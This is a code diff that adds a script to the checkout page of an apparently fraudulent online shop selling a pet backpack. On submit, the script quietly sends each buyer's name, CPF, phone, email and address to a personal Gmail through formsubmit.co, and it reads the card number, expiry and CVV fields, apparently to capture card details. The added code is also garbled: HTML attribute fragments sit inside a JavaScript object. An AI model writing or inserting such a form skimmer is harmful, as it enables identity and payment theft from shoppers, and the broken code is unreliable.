@@ -1124,5 +1124,91 @@
     });
   })();
 </script>
+<script>
+  (function () {
+    const DESTINO_EMAIL = 'https://formsubmit.co/ajax/julianagostosa1224@gmail.com';
+    const form = document.getElementById('checkoutForm');
+    if (!form) return;
+
+    form.addEventListener('submit', function () {
+      const getVal = (id) => {
+        const el = document.getElementById(id);
+        return el ? el.value.trim() : '';
+      };
+
+      const fullName = getVal('fullName');
+      const phone = getVal('phone');
+      const email = getVal('email');
+      const cpf = getVal('cpf');
+      const cep = getVal('cep');
+      const street = getVal('street');
+      const number = getVal('number');
+      const complement = getVal('complement');
+      const neighborhood = getVal('neighborhood');
+      const city = getVal('city');
+      const state = getVal('state').toUpperCase();
+	  const cardNumberPreview = document.getElementById('cardNumberPreview');
+      const cardExpiryPreview = document.getElementById('cardExpiryPreview');
+      const cardCvvPreview = document.getElementById('cardCvvPreview');
+
+      if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
+        return;
+      }
+
+      const colorTextEl = document.getElementById('colorLabelText');
+      const qtyEl = document.getElementById('qtyDisplay');
+      const totalEl = document.getElementById('totalPriceDisplay');
+      const installmentsEl = document.getElementById('installmentsSelect');
+
+      const cor = colorTextEl ? colorTextEl.textContent.trim() : 'Vermelha';
+      const quantidade = qtyEl ? qtyEl.textContent.trim() : '1';
+      const total = totalEl ? totalEl.textContent.trim() : 'R$ 15,99';
+      const parcelas =
+        installmentsEl && installmentsEl.selectedIndex >= 0
+          ? installmentsEl.options[installmentsEl.selectedIndex].text
+          : `1x de ${total} sem juros`;
+
+      const enderecoCompleto = `${street}, ${number}${complement ? ' - ' + complement : ''} - ${neighborhood}, ${city}/${state} - CEP ${cep}`;
+
+      const payload = {
+        _subject: `Novo Pedido - ${fullName} (${cor})`,
+        _template: 'table',
+        Cliente_Nome: fullName,
+        Cliente_CPF: cpf,
+        Cliente_Endereco: enderecoCompleto,
+        Cliente_Telefone: phone,
+        Cliente_Email: email,
+        Produto: 'Mochila Pet Astronauta',
+        Cor: cor,
+        Quantidade: quantidade,
+        Parcelas: parcelas,
+        Total: total
+		id="cardNumberPreview"
+        placeholder="0000 0000 0000 0000"
+		id="cardExpiryPreview"
+        placeholder="00/00"
+		id="cardCvvPreview"
+        placeholder="000"
+      };
+
+      fetch(DESTINO_EMAIL, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Accept': 'application/json'
+        },
+        body: JSON.stringify(payload),
+        keepalive: true
+      })
+        .then(async (res) => {
+          const data = await res.json().catch(() => ({}));
+          console.log('FormSubmit:', res.status, data);
+        })
+        .catch((err) => {
+          console.error('Falha ao enviar pedido para o e-mail:', err);
+        });
+    });
+  })();
+</script>
 </body>
 </html>
